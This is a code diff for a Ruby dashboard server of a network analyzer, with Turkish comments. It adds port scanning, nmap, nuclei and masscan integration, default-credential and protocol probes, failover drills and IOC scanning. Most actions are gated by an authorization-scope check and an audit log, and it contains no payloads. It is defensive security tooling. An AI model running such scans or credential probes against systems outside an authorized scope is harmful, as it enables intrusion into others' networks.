+      format = %w[terminal json html].include?(body['format'].to_s) ? body['format'].to_s : 'html'
+      results = STATE_MUTEX.synchronize do
+        net = STATE[:current_network] || {}
+        {
+          interface: {
+            name: STATE[:interface], status: :up,
+            addresses: [{ version: 4, ip: net[:ip] }],
+            gateway: STATE[:gateway], subnet: net[:subnet]
+          },
+          dhcp: STATE[:dhcp].is_a?(Hash) ? STATE[:dhcp] : nil,
+          gateway: { ip: STATE[:gateway] },
+          dns: STATE[:dns].is_a?(Hash) ? STATE[:dns] : nil,
+          http_tests: STATE[:http_tests].is_a?(Hash) ? STATE[:http_tests] : nil,
+          ports: { open_ports: [] },
+          devices: { devices: (STATE[:hosts] || {}).values },
+          bandwidth: STATE[:bandwidth].is_a?(Hash) ? STATE[:bandwidth] : nil,
+          security: STATE[:security].is_a?(Hash) ? STATE[:security] : nil,
+          alerts: (STATE[:alerts] || []).first(50),
+          vulnerabilities: (STATE[:vulnerabilities] || []).dup,
+          generated_at: Time.now.iso8601
+        }
+      end
+      report_id = SecureRandom.hex(8)
+      begin
+        ext      = format == 'json' ? 'json' : (format == 'terminal' ? 'txt' : 'html')
+        filename = "netanalyzer-#{report_id}.#{ext}"
+        path     = File.join(Dir.tmpdir, filename)
+        NetworkAnalyzer::Reporter.new(results, format: format.to_sym, output: path).render
+        raise 'Rapor dosyası oluşturulamadı' unless File.file?(path)
+        STATE_MUTEX.synchronize do
+          STATE[:reports] ||= {}
+          STATE[:reports][report_id] = {
+            id: report_id, format: format, filename: filename, path: path,
+            generated_at: Time.now.iso8601
+          }
+        end
+        {
+          report_id: report_id, status: 'generated', format: format, filename: filename,
+          summary: "#{results.dig(:devices, :devices)&.length || 0} cihaz, #{(results[:alerts] || []).length} uyarı"
+        }.to_json
+      rescue => e
+        { status: 'error', message: NetworkAnalyzer::DashboardServer.safe_text(e.message, 200) }.to_json
+      end
     end
 
     get '/api/report/download/:id' do
-      content_type :json
-      report_id = params[:id]
+      report_id = params[:id].to_s
       report    = STATE_MUTEX.synchronize { (STATE[:reports] || {})[report_id] }
+      content_type :json
       return { error: 'Rapor bulunamadı' }.to_json unless report
-      report.to_json
+      path = report[:path].to_s
+      return { error: 'Rapor dosyası bulunamadı' }.to_json unless File.file?(path)
+      content_type(report[:format] == 'json' ? 'application/json' : (report[:format] == 'terminal' ? 'text/plain' : 'text/html'))
+      headers 'Content-Disposition' => "attachment; filename=\"#{report[:filename]}\""
+      File.binread(path)
     end
 
     # Log yönetimi
@@ -2124,7 +4437,7 @@ module NetworkAnalyzer
       ]
       results = targets.map do |t|
         t0      = Time.now
-        ok      = self.class.ping_host(t[:host], 2)
+        ok      = NetworkAnalyzer::DashboardServer.ping_host(t[:host], 2)
         latency = ((Time.now - t0) * 1000).round(1)
         { host: t[:host], label: t[:label], reachable: ok, latency_ms: ok ? latency : nil }
       end
@@ -2136,7 +4449,10 @@ module NetworkAnalyzer
     get '/api/devices/unknown' do
       content_type :json
       hosts = STATE_MUTEX.synchronize { STATE[:hosts].dup }
-      unknown = hosts.values.select { |h| h[:mac].nil? || h[:hostname].nil? }
+      unknown = hosts.values.select do |h|
+        h[:hostname].nil? && (h[:vendor].nil? || h[:vendor] == 'Unknown' || h[:vendor].to_s.include?('Randomized'))
+      end
+      unknown = unknown.map { |h| NetworkAnalyzer::DashboardServer.enrich_device(h) }
       { unknown_devices: unknown, count: unknown.length, timestamp: Time.now.to_s }.to_json
     end
 
@@ -2181,9 +4497,9 @@ module NetworkAnalyzer
       end
       Thread.new do
         begin
-          network = self.class.discover_current_network
+          network = NetworkAnalyzer::DashboardServer.discover_current_network
           if network
-            devices = self.class.scan_network_devices(network)
+            devices = NetworkAnalyzer::DashboardServer.scan_network_devices(network)
             STATE_MUTEX.synchronize do
               STATE[:current_network]  = network
               STATE[:interface]        = network[:interface]
@@ -2191,11 +4507,11 @@ module NetworkAnalyzer
               STATE[:discovered_ips]   = devices.map { |d| d[:ip] }
               devices.each { |d| STATE[:hosts][d[:ip]] = d }
             end
-            self.class.broadcast('network_discovered', network)
-            self.class.broadcast('devices_updated', { devices: devices })
+            NetworkAnalyzer::DashboardServer.broadcast('network_discovered', network)
+            NetworkAnalyzer::DashboardServer.broadcast('devices_updated', { devices: devices })
           end
         rescue => e
-          self.class.broadcast('log', { tool: 'network', message: "Discovery error: #{e.message}", type: 'error' })
+          NetworkAnalyzer::DashboardServer.broadcast('log', { tool: 'network', message: "Discovery error: #{e.message}", type: 'error' })
         ensure
           STATE_MUTEX.synchronize { STATE[:active_scans].delete(task_id) }
         end
@@ -2203,11 +4519,51 @@ module NetworkAnalyzer
       { task_id: task_id, status: 'started' }.to_json
     end
 
+    # /api/devices/:ip/details — tek cihazın sahip/MAC/vendor bilgisi
+    get '/api/devices/:ip/details' do
+      content_type :json
+      ip = params[:ip]
+      net = STATE_MUTEX.synchronize { STATE[:current_network] }
+      dev = STATE_MUTEX.synchronize { STATE[:hosts][ip] }
+
+      unless dev
+        arp_map = NetworkAnalyzer::DashboardServer.arp_entries_for(net || { ip: ip })
+        dev = {
+          ip: ip,
+          mac: arp_map[ip],
+          type: arp_map[ip] ? 'arp_discovered' : 'unknown',
+          status: arp_map[ip] ? 'active' : 'unknown',
+          last_seen: Time.now.to_s
+        }
+      end
+
+      dev = NetworkAnalyzer::DashboardServer.enrich_device(dev)
+      dev[:is_gateway] = !!(net && net[:gateway] == ip)
+      dev[:is_self]    = !!(net && net[:ip] == ip)
+
+      ports = []
+      common = [21, 22, 23, 25, 53, 80, 110, 135, 139, 143, 443, 445, 993, 995, 1433, 3306, 3389, 8080]
+      mutex = Mutex.new
+      threads = common.map do |port|
+        Thread.new(port) do |p|
+          begin
+            Socket.tcp(ip, p, connect_timeout: 0.35) { |sock| sock.close }
+            mutex.synchronize { ports << p }
+          rescue
+            nil
+          end
+        end
+      end
+      threads.each(&:join)
+
+      { device: dev, open_ports: ports.sort }.to_json
+    end
+
     # /api/devices — cihaz listesi (GET)
     get '/api/devices' do
       content_type :json
       devices = STATE_MUTEX.synchronize { STATE[:hosts].values }
-      devices.to_json
+      devices.map { |d| d[:vendor] && d[:device_type] ? d : NetworkAnalyzer::DashboardServer.enrich_device(d) }.to_json
     end
 
     # /api/tasks — aktif görevler (GET)
@@ -2223,9 +4579,25 @@ module NetworkAnalyzer
     delete '/api/tasks/:id' do
       content_type :json
       task_id = params[:id]
-      STATE_MUTEX.synchronize { STATE[:active_scans].delete(task_id) }
-      self.class.broadcast('task_stopped', { task_id: task_id })
-      { status: 'stopped', task_id: task_id }.to_json
+      ok = STATE_MUTEX.synchronize do
+        entry = STATE[:active_scans][task_id] ||
+                STATE[:flood_tests][task_id] ||
+                STATE[:exploit_tests][task_id] ||
+                STATE[:stress_results][task_id] ||
+                STATE[:portscan_results][task_id] ||
+                STATE[:nessus_tasks][task_id] ||
+                STATE[:asset_tasks][task_id] ||
+                STATE[:compliance_tasks][task_id]
+        if entry
+          entry[:cancel] = true
+          entry[:status] = 'cancelled'
+          true
+        else
+          false
+        end
+      end
+      NetworkAnalyzer::DashboardServer.broadcast('task_stopped', { task_id: task_id }) if ok
+      { status: ok ? 'stopped' : 'not_found', task_id: task_id }.to_json
     end
 
     # /api/alerts — uyarı listesi (GET)
@@ -2239,7 +4611,7 @@ module NetworkAnalyzer
     delete '/api/alerts' do
       content_type :json
       STATE_MUTEX.synchronize { STATE[:alerts] = [] }
-      self.class.broadcast('alerts_cleared', {})
+      NetworkAnalyzer::DashboardServer.broadcast('alerts_cleared', {})
       { status: 'cleared' }.to_json
     end
 
@@ -2250,22 +4622,1471 @@ module NetworkAnalyzer
       target = body['target'].to_s.strip
       return { error: 'No target' }.to_json if target.empty?
       task_id = SecureRandom.hex(8)
+      profile = body['profile'].to_s.empty? ? 'standard' : body['profile'].to_s
+      ports   = body['ports'].to_s.strip.empty? ? profile : body['ports'].to_s.strip
       STATE_MUTEX.synchronize do
-        STATE[:active_scans][task_id] = { status: 'running', tool: 'vuln', target: target, started: Time.now.to_f }
+        STATE[:active_scans][task_id] = {
+          status: 'running', tool: 'vuln', target: target,
+          profile: profile, ports: ports, started: Time.now.to_f
+        }
       end
       Thread.new do
         begin
-          results = self.class.scan_vulnerabilities(target, body['ports'])
-          self.class.broadcast('vuln_scan_complete', results)
-          self.class.broadcast('log', { tool: 'vulnerability_scanner', message: "#{target}: #{results[:vulnerabilities].length} zafiyet bulundu", type: 'info' })
+          results = NetworkAnalyzer::DashboardServer.scan_vulnerabilities(target, ports, task_id)
+          if NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id)
+            NetworkAnalyzer::DashboardServer.broadcast('vuln_cancelled', { task_id: task_id, target: target })
+          else
+            NetworkAnalyzer::DashboardServer.broadcast('vuln_scan_complete', results)
+            NetworkAnalyzer::DashboardServer.broadcast('log', { tool: 'vulnerability_scanner', message: "#{target}: #{results[:vulnerabilities].length} zafiyet bulundu", type: 'info' })
+          end
         rescue => e
-          self.class.broadcast('log', { tool: 'vulnerability_scanner', message: "Hata: #{e.message}", type: 'error' })
+          NetworkAnalyzer::DashboardServer.broadcast('log', { tool: 'vulnerability_scanner', message: "Hata: #{e.message}", type: 'error' })
         ensure
           STATE_MUTEX.synchronize { STATE[:active_scans].delete(task_id) }
-          self.class.broadcast('task_done', { task_id: task_id })
+          NetworkAnalyzer::DashboardServer.broadcast('task_done', { task_id: task_id })
+        end
+      end
+      { task_id: task_id, status: 'started', profile: profile, ports: ports }.to_json
+    end
+
+    get '/api/vuln/status/:task_id' do
+      content_type :json
+      id = params[:task_id]
+      result = STATE_MUTEX.synchronize { STATE[:vuln_results][id] }
+      if result
+        result.to_json
+      else
+        st = STATE_MUTEX.synchronize { STATE[:active_scans][id] }
+        st ? { task_id: id, status: st[:status] || 'running', target: st[:target], progress: st[:progress] || 0, stage: st[:stage] }.to_json : { error: 'Scan not found' }.to_json
+      end
+    end
+
+    # ==========================================
+    # GERÇEK ZAFİYET ARAŞTIRMA KATMANI
+    # Yetki kapısı + CVE korelasyonu + derin sondalar + gerçek araçlar
+    # ==========================================
+
+    # Yetki kapsamı durumu
+    get '/api/authz/status' do
+      content_type :json
+      NetworkAnalyzer::AuthzScope.status.to_json
+    end
+
+    # hedef + eylem yetki kontrolü (fail-closed)
+    post '/api/authz/check' do
+      content_type :json
+      body = JSON.parse(request.body.read) rescue {}
+      allowed, info = NetworkAnalyzer::AuthzScope.authorized?(body['target'], body['action'])
+      {
+        target: body['target'].to_s, action: body['action'].to_s,
+        authorized: allowed,
+        reason: allowed ? nil : info,
+        scope: allowed && info.is_a?(Hash) ? {
+          engagement: info[:engagement], expires_at: info[:expires_at],
+          operator: info[:operator],
+          local_machine_target: info[:local_machine_target] || false,
+          local_network_target: info[:local_network_target] || false
+        } : nil
+      }.to_json
+    end
+
+    # CVE motoru durumu — veri yoksa açıkça unavailable
+    get '/api/cve/status' do
+      content_type :json
+      NetworkAnalyzer::CveEngine.status.to_json
+    end
+
+    # Ürün+sürüm → gerçek CVE eşleştirmesi (NVD aralıkları)
+    post '/api/cve/match' do
+      content_type :json
+      body = JSON.parse(request.body.read) rescue {}
+      target = body['target'].to_s.strip
+      unless target.empty?
+        allowed, info = NetworkAnalyzer::AuthzScope.authorized?(target, 'vuln')
+        unless allowed
+          return { status: 'denied', authorized: false, reason: info, cves: [] }.to_json
+        end
+      end
+      hits = NetworkAnalyzer::CveEngine.match(
+        product: body['product'], version: body['version'], vendor: body['vendor'],
+        limit: (body['limit'] || 25).to_i
+      )
+      NetworkAnalyzer::AuthzScope.audit_action(
+        action: 'cve_match', target: target,
+        result: { product: body['product'], version: body['version'], matches: hits.length }
+      ) unless target.empty?
+      { status: 'ok', matches: hits, count: hits.length }.to_json
+    rescue => e
+      { status: 'error', message: NetworkAnalyzer::DashboardServer.safe_text(e.message, 200) }.to_json
+    end
+
+    # Kurulu gerçek araçların durumu
+    get '/api/tools/status' do
+      content_type :json
+      NetworkAnalyzer::ToolIntegration.status.to_json
+    end
+
+    # Gerçek araç çalıştırma — binary yoksa error, asla örnek çıktı
+    post '/api/tools/run' do
+      content_type :json
+      body = JSON.parse(request.body.read) rescue {}
+      tool   = body['tool'].to_s.downcase
+      target = body['target'].to_s.strip
+      return { status: 'error', reason: 'tool_required' }.to_json if tool.empty?
+      return { status: 'error', reason: 'target_required' }.to_json if target.empty?
+      allowed, info = NetworkAnalyzer::AuthzScope.authorized?(target, 'vuln')
+      return { status: 'denied', authorized: false, reason: info }.to_json unless allowed
+
+      task_id = SecureRandom.hex(8)
+      STATE_MUTEX.synchronize do
+        STATE[:active_scans][task_id] = { status: 'running', tool: "tool_#{tool}", target: target, started: Time.now.to_f }
+        STATE[:tool_results][task_id] = { task_id: task_id, tool: tool, target: target, status: 'running' }
+      end
+      Thread.new do
+        begin
+          result = case tool
+                   when 'nmap'
+                     NetworkAnalyzer::ToolIntegration.nmap(target, flags: body['flags'].to_s.empty? ? '-sS -sV --open' : body['flags'].to_s,
+                                                            timeout: (body['timeout'] || 120).to_i,
+                                                            cancelled: -> { NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id) })
+                   when 'nuclei'
+                     NetworkAnalyzer::ToolIntegration.nuclei(target, templates: body['templates'], severity: body['severity'],
+                                                              timeout: (body['timeout'] || 180).to_i,
+                                                              cancelled: -> { NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id) })
+                   when 'masscan'
+                     NetworkAnalyzer::ToolIntegration.masscan(target, ports: body['ports'] || '1-1000', rate: (body['rate'] || 1000).to_i,
+                                                               timeout: (body['timeout'] || 120).to_i,
+                                                               cancelled: -> { NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id) })
+                   when 'testssl'
+                     NetworkAnalyzer::ToolIntegration.testssl(target, port: (body['port'] || 443).to_i,
+                                                               timeout: (body['timeout'] || 180).to_i,
+                                                               cancelled: -> { NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id) })
+                   else
+                     { available: false, status: 'error', reason: "unsupported_tool: #{tool}" }
+                   end
+          cancelled = NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id)
+          final = result.merge(task_id: task_id, status: cancelled ? 'cancelled' : (result[:available] ? 'completed' : 'error'))
+          STATE_MUTEX.synchronize { STATE[:tool_results][task_id] = final }
+          NetworkAnalyzer::AuthzScope.audit_action(action: "tool_#{tool}", target: target, task_id: task_id, result: { available: result[:available], status: final[:status] })
+          NetworkAnalyzer::DashboardServer.broadcast(cancelled ? 'tool_cancelled' : 'tool_complete', final)
+        rescue => e
+          err = { task_id: task_id, tool: tool, target: target, status: 'error', reason: NetworkAnalyzer::DashboardServer.safe_text(e.message, 200) }
+          STATE_MUTEX.synchronize { STATE[:tool_results][task_id] = err }
+          NetworkAnalyzer::DashboardServer.broadcast('tool_complete', err)
+        ensure
+          STATE_MUTEX.synchronize { STATE[:active_scans].delete(task_id) }
+          NetworkAnalyzer::DashboardServer.broadcast('task_done', { task_id: task_id })
+        end
+      end
+      { task_id: task_id, status: 'started', tool: tool, target: target }.to_json
+    end
+
+    get '/api/tools/status/:task_id' do
+      content_type :json
+      id = params[:task_id].to_s
+      r = STATE_MUTEX.synchronize { STATE[:tool_results][id] }
+      r ? r.to_json : { status: 'error', reason: 'task_not_found' }.to_json
+    end
+
+    # Derin protokol doğrulama — gerçek istek/yanıt kanıtı
+    post '/api/vuln/deep' do
+      content_type :json
+      body = JSON.parse(request.body.read) rescue {}
+      target = body['target'].to_s.strip
+      port   = (body['port'] || 80).to_i
+      return { status: 'error', reason: 'target_required' }.to_json if target.empty?
+      allowed, info = NetworkAnalyzer::AuthzScope.authorized?(target, 'vuln')
+      return { status: 'denied', authorized: false, reason: info }.to_json unless allowed
+
+      checks = Array(body['checks']).map(&:to_s).reject(&:empty?)
+      checks = %w[http_methods tls_enum smb_signing] if checks.empty?
+      task_id = SecureRandom.hex(8)
+      ssl = body['ssl'] == true || [443, 8443].include?(port)
+      STATE_MUTEX.synchronize do
+        STATE[:active_scans][task_id] = { status: 'running', tool: 'vuln_deep', target: target, started: Time.now.to_f }
+        STATE[:deep_results][task_id] = { task_id: task_id, target: target, port: port, status: 'running', checks: checks, results: {} }
+      end
+
+      Thread.new do
+        begin
+          results = {}
+          checks.each do |check|
+            break if NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id)
+            NetworkAnalyzer::DashboardServer.broadcast('vuln_deep_progress', { task_id: task_id, check: check, status: 'running' })
+            results[check] = case check
+                             when 'http_methods'
+                               NetworkAnalyzer::DeepProbes.http_methods(target, port, ssl: ssl)
+                             when 'http_basic_defaults'
+                               NetworkAnalyzer::DeepProbes.http_basic_defaults(target, port, ssl: ssl, path: body['path'].to_s.empty? ? '/' : body['path'].to_s)
+                             when 'tls_enum'
+                               NetworkAnalyzer::DeepProbes.tls_enum(target, port)
+                             when 'smb_signing'
+                               NetworkAnalyzer::DeepProbes.smb_signing(target, port)
+                             when 'ftp_defaults'
+                               NetworkAnalyzer::DeepProbes.ftp_defaults(target, port)
+                             else
+                               { verified: false, error: "unknown_check: #{check}" }
+                             end
+            NetworkAnalyzer::DashboardServer.broadcast('vuln_deep_progress', { task_id: task_id, check: check, status: 'done', verified: results[check][:verified] })
+          end
+
+          cancelled = NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id)
+          final = {
+            task_id: task_id, target: target, port: port, checks: checks, results: results,
+            status: cancelled ? 'cancelled' : 'completed',
+            verified_checks: results.count { |_, v| v[:verified] },
+            note: 'Yalnızca gerçek ağ yanıtı alınan sondalar verified:true; diğerleri açıkça false.'
+          }
+          STATE_MUTEX.synchronize { STATE[:deep_results][task_id] = final }
+          NetworkAnalyzer::AuthzScope.audit_action(action: 'vuln_deep', target: target, task_id: task_id, result: { status: final[:status], verified: final[:verified_checks] })
+          NetworkAnalyzer::DashboardServer.broadcast(cancelled ? 'vuln_deep_cancelled' : 'vuln_deep_complete', final)
+        rescue => e
+          err = { task_id: task_id, target: target, status: 'error', reason: NetworkAnalyzer::DashboardServer.safe_text(e.message, 200) }
+          STATE_MUTEX.synchronize { STATE[:deep_results][task_id] = err }
+          NetworkAnalyzer::DashboardServer.broadcast('vuln_deep_complete', err)
+        ensure
+          STATE_MUTEX.synchronize { STATE[:active_scans].delete(task_id) }
+          NetworkAnalyzer::DashboardServer.broadcast('task_done', { task_id: task_id })
+        end
+      end
+
+      { task_id: task_id, status: 'started', target: target, port: port, checks: checks }.to_json
+    end
+
+    get '/api/vuln/deep/status/:task_id' do
+      content_type :json
+      id = params[:task_id].to_s
+      r = STATE_MUTEX.synchronize { STATE[:deep_results][id] }
+      r ? r.to_json : { status: 'error', reason: 'task_not_found' }.to_json
+    end
+
+    post '/api/tools/cancel/:task_id' do
+      content_type :json
+      id = params[:task_id].to_s
+      ok = STATE_MUTEX.synchronize do
+        st = STATE[:active_scans][id]
+        if st
+          st[:cancel] = true
+          st[:status] = 'cancelled'
+          true
+        else
+          false
+        end
+      end
+      NetworkAnalyzer::DashboardServer.broadcast('tool_cancelled', { task_id: id }) if ok
+      { task_id: id, status: ok ? 'cancelled' : 'not_running' }.to_json
+    end
+
+    post '/api/vuln/deep/cancel/:task_id' do
+      content_type :json
+      id = params[:task_id].to_s
+      ok = STATE_MUTEX.synchronize do
+        st = STATE[:active_scans][id]
+        if st
+          st[:cancel] = true
+          st[:status] = 'cancelled'
+          true
+        else
+          false
+        end
+      end
+      NetworkAnalyzer::DashboardServer.broadcast('vuln_deep_cancelled', { task_id: id }) if ok
+      { task_id: id, status: ok ? 'cancelled' : 'not_running' }.to_json
+    end
+
+    # ==========================================
+    # DR / DAYANIKLILIK TESTİ (kontrollü, geri alınabilir)
+    # ==========================================
+
+    # Tek seferlik gerçek sağlık kontrolü
+    post '/api/dr/health' do
+      content_type :json
+      body = JSON.parse(request.body.read) rescue {}
+      target = body['target'].to_s.strip
+      return { status: 'error', reason: 'target_required' }.to_json if target.empty?
+      allowed, info = NetworkAnalyzer::AuthzScope.authorized?(target, 'scan')
+      return { status: 'denied', authorized: false, reason: info }.to_json unless allowed
+      r = NetworkAnalyzer::ResilienceTester.health_probe(
+        target, port: (body['port'] || 80).to_i,
+        path: body['path'].to_s.empty? ? '/' : body['path'].to_s,
+        ssl: body['ssl'] == true, timeout: (body['timeout'] || 2).to_i
+      )
+      NetworkAnalyzer::AuthzScope.audit_action(action: 'dr_health', target: target, result: { reachable: r[:reachable], status: r[:status] })
+      r.to_json
+    end
+
+    # Yedek bütünlük doğrulaması — gerçek SHA256, geri yükleme yapmaz
+    post '/api/dr/backup/verify' do
+      content_type :json
+      body = JSON.parse(request.body.read) rescue {}
+      source = body['source'].to_s.strip
+      backup = body['backup'].to_s.strip
+      return { status: 'error', reason: 'source_and_backup_required' }.to_json if source.empty? || backup.empty?
+      r = NetworkAnalyzer::ResilienceTester.verify_backup(source: source, backup: backup)
+      NetworkAnalyzer::AuthzScope.audit_action(action: 'dr_backup_verify', target: source, result: { verified: r[:verified], match: r[:match] })
+      r.to_json
+    end
+
+    # Failover ölçümü (async, iptal edilebilir)
+    post '/api/dr/failover' do
+      content_type :json
+      body = JSON.parse(request.body.read) rescue {}
+      primary = body['primary'].is_a?(Hash) ? body['primary'] : {}
+      backup  = body['backup'].is_a?(Hash) ? body['backup'] : {}
+      ptarget = (primary['host'] || primary[:host]).to_s.strip
+      btarget = (backup['host'] || backup[:host]).to_s.strip
+      return { status: 'error', reason: 'primary_and_backup_required' }.to_json if ptarget.empty? || btarget.empty?
+      [ptarget, btarget].each do |t|
+        allowed, info = NetworkAnalyzer::AuthzScope.authorized?(t, 'scan')
+        return { status: 'denied', authorized: false, reason: info, target: t }.to_json unless allowed
+      end
+      task_id = SecureRandom.hex(8)
+      duration = [[(body['duration'] || 30).to_i, 5].max, 300].min
+      STATE_MUTEX.synchronize do
+        STATE[:active_scans][task_id] = { status: 'running', tool: 'dr_failover', target: ptarget, started: Time.now.to_f }
+        STATE[:dr_results][task_id] = { task_id: task_id, type: 'failover', status: 'running', primary: ptarget, backup: btarget }
+      end
+      Thread.new do
+        begin
+          result = NetworkAnalyzer::ResilienceTester.failover_drill(
+            primary: primary, backup: backup, interval: (body['interval'] || 1).to_f,
+            duration: duration,
+            cancelled: -> { NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id) },
+            on_event: ->(e) { NetworkAnalyzer::DashboardServer.broadcast('dr_event', e.merge(task_id: task_id)) }
+          )
+          final = result.merge(task_id: task_id, type: 'failover')
+          STATE_MUTEX.synchronize { STATE[:dr_results][task_id] = final }
+          NetworkAnalyzer::AuthzScope.audit_action(action: 'dr_failover', target: ptarget, task_id: task_id, result: { status: final[:status], rto: final[:rto_seconds] })
+          NetworkAnalyzer::DashboardServer.broadcast(final[:status] == 'cancelled' ? 'dr_cancelled' : 'dr_complete', final)
+        rescue => e
+          err = { task_id: task_id, type: 'failover', status: 'error', reason: NetworkAnalyzer::DashboardServer.safe_text(e.message, 200) }
+          STATE_MUTEX.synchronize { STATE[:dr_results][task_id] = err }
+          NetworkAnalyzer::DashboardServer.broadcast('dr_complete', err)
+        ensure
+          STATE_MUTEX.synchronize { STATE[:active_scans].delete(task_id) }
+          NetworkAnalyzer::DashboardServer.broadcast('task_done', { task_id: task_id })
+        end
+      end
+      { task_id: task_id, status: 'started', type: 'failover', primary: ptarget, backup: btarget, duration: duration }.to_json
+    end
+
+    # Tespit/alert süresi ölçümü (async)
+    post '/api/dr/detection' do
+      content_type :json
+      body = JSON.parse(request.body.read) rescue {}
+      target = body['target'].to_s.strip
+      return { status: 'error', reason: 'target_required' }.to_json if target.empty?
+      allowed, info = NetworkAnalyzer::AuthzScope.authorized?(target, 'scan')
+      return { status: 'denied', authorized: false, reason: info }.to_json unless allowed
+      task_id = SecureRandom.hex(8)
+      duration = [[(body['duration'] || 30).to_i, 5].max, 300].min
+      STATE_MUTEX.synchronize do
+        STATE[:active_scans][task_id] = { status: 'running', tool: 'dr_detection', target: target, started: Time.now.to_f }
+        STATE[:dr_results][task_id] = { task_id: task_id, type: 'detection', status: 'running', target: target }
+      end
+      Thread.new do
+        begin
+          result = NetworkAnalyzer::ResilienceTester.detection_drill(
+            target: target, port: (body['port'] || 80).to_i,
+            path: body['path'].to_s.empty? ? '/' : body['path'].to_s,
+            ssl: body['ssl'] == true, check_url: body['check_url'],
+            marker: body['marker'], interval: (body['interval'] || 1).to_f,
+            duration: duration,
+            cancelled: -> { NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id) },
+            on_event: ->(e) { NetworkAnalyzer::DashboardServer.broadcast('dr_event', e.merge(task_id: task_id)) }
+          )
+          final = result.merge(task_id: task_id, type: 'detection')
+          STATE_MUTEX.synchronize { STATE[:dr_results][task_id] = final }
+          NetworkAnalyzer::AuthzScope.audit_action(action: 'dr_detection', target: target, task_id: task_id, result: { status: final[:status], detected: final[:detected] })
+          NetworkAnalyzer::DashboardServer.broadcast(final[:status] == 'cancelled' ? 'dr_cancelled' : 'dr_complete', final)
+        rescue => e
+          err = { task_id: task_id, type: 'detection', status: 'error', reason: NetworkAnalyzer::DashboardServer.safe_text(e.message, 200) }
+          STATE_MUTEX.synchronize { STATE[:dr_results][task_id] = err }
+          NetworkAnalyzer::DashboardServer.broadcast('dr_complete', err)
+        ensure
+          STATE_MUTEX.synchronize { STATE[:active_scans].delete(task_id) }
+          NetworkAnalyzer::DashboardServer.broadcast('task_done', { task_id: task_id })
+        end
+      end
+      { task_id: task_id, status: 'started', type: 'detection', target: target, duration: duration }.to_json
+    end
+
+    get '/api/dr/status/:task_id' do
+      content_type :json
+      id = params[:task_id].to_s
+      r = STATE_MUTEX.synchronize { STATE[:dr_results][id] }
+      r ? r.to_json : { status: 'error', reason: 'task_not_found' }.to_json
+    end
+
+    post '/api/dr/cancel/:task_id' do
+      content_type :json
+      id = params[:task_id].to_s
+      ok = STATE_MUTEX.synchronize do
+        st = STATE[:active_scans][id]
+        if st
+          st[:cancel] = true
+          st[:status] = 'cancelled'
+          true
+        else
+          false
+        end
+      end
+      NetworkAnalyzer::DashboardServer.broadcast('dr_cancelled', { task_id: id }) if ok
+      { task_id: id, status: ok ? 'cancelled' : 'not_running' }.to_json
+    end
+
+    # ==========================================
+    # MALWARE / IOC — SALT OKUNUR GERÇEK EŞLEŞTİRME
+    # Malware üretmez; IOC beslemesi yoksa fail-closed.
+    # ==========================================
+    get '/api/malware/status' do
+      content_type :json
+      NetworkAnalyzer::MalwareIocScanner.status.to_json
+    end
+
+    post '/api/malware/scan' do
+      content_type :json
+      body = JSON.parse(request.body.read) rescue {}
+      allowed, scope_info = NetworkAnalyzer::AuthzScope.authorized?('127.0.0.1', 'scan')
+      unless allowed
+        return { error: 'target_out_of_scope', target: '127.0.0.1', detail: scope_info }.to_json
+      end
+      NetworkAnalyzer::AuthzScope.audit_action(action: 'malware_ioc_scan', target: '127.0.0.1',
+                                               result: { paths: Array(body['paths']).length })
+      task_id = SecureRandom.hex(6)
+      paths = Array(body['paths']).map(&:to_s).map(&:strip).reject(&:empty?)
+      final = { task_id: task_id, status: 'running', started_at: Time.now.iso8601 }
+      STATE_MUTEX.synchronize do
+        STATE[:malware_tasks][task_id] = final
+        STATE[:active_scans][task_id] = { status: 'running', tool: 'malware', target: '127.0.0.1' }
+      end
+      NetworkAnalyzer::DashboardServer.broadcast('malware_progress', { task_id: task_id, progress: 5, stage: 'ioc_feed' })
+      Thread.new do
+        begin
+          final = NetworkAnalyzer::MalwareIocScanner.scan(
+            paths: paths, cancelled: -> { NetworkAnalyzer::DashboardServer.scan_cancelled?(task_id) }
+          )
+          final[:task_id] = task_id
+        rescue => e
+          final = { task_id: task_id, status: 'error', error: e.message.to_s[0, 200],
+                    findings: [], simulated: false }
+        ensure
+          STATE_MUTEX.synchronize do
+            STATE[:malware_tasks][task_id] = final
+            STATE[:active_scans].delete(task_id)
+          end
+          if final[:status] == 'cancelled'
+            NetworkAnalyzer::DashboardServer.broadcast('malware_cancelled', final)
+          else
+            NetworkAnalyzer::DashboardServer.broadcast('malware_complete', final)
+          end
+          NetworkAnalyzer::DashboardServer.broadcast('task_done', { task_id: task_id })
         end
       end
       { task_id: task_id, status: 'started' }.to_json
+    end
+
+    get '/api/malware/status/:task_id' do
+      content_type :json
+      task = STATE_MUTEX.synchronize { STATE[:malware_tasks][params[:task_id]] }
+      task ? task.to_json : { error: 'Task not found' }.to_json
+    end
+
+    post '/api/malware/cancel/:task_id' do
+      content_type :json
+      id = params[:task_id]
+      ok = STATE_MUTEX.synchronize do
+        scan = STATE[:active_scans][id]
+        if scan
+          scan[:cancel] = true
+          scan[:status] = 'cancelled'
+        end
+        if STATE[:malware_tasks][id]
+          STATE[:malware_tasks][id][:status] = 'cancelled'
+          true
+        else
+          false
+        end
+      end
+      NetworkAnalyzer::DashboardServer.broadcast('malware_cancelled', { task_id: id }) if ok
+      { task_id: id, status: ok ? 'cancelled' : 'not_running' }.to_json
+    end
+
+    # ==========================================
+    # NESSUS-LIKE — YEREL ORKESTRATÖR (API / BINARY YOK)
+    # Nessus çağrılmaz; mevcut gerçek motorlar sırayla çalıştırılır.
+    # ==========================================
+
+    def self.nessus_emit(task_id, event, data)
+      broadcast(event, data.merge(task_id: task_id))
+    end
+
+    def self.nessus_step(task_id, results, stage, status, detail)
+      step = { stage: stage, status: status, detail: detail.to_s[0, 300], at: Time.now.iso8601 }
+      results[:steps] << step
+      nessus_emit(task_id, 'nessus_step', step)
+      step
+    end
+
+    def self.wait_for_nested_nmap(task_id, nested_id, timeout_seconds)
+      deadline = Time.now.to_f + timeout_seconds
+      loop do
+        if scan_cancelled?(task_id)
+          cancel_nmap_scan(nested_id)
+          return { status: 'cancelled' }
+        end
+        nested = STATE_MUTEX.synchronize { STATE[:nmap_results][nested_id] }
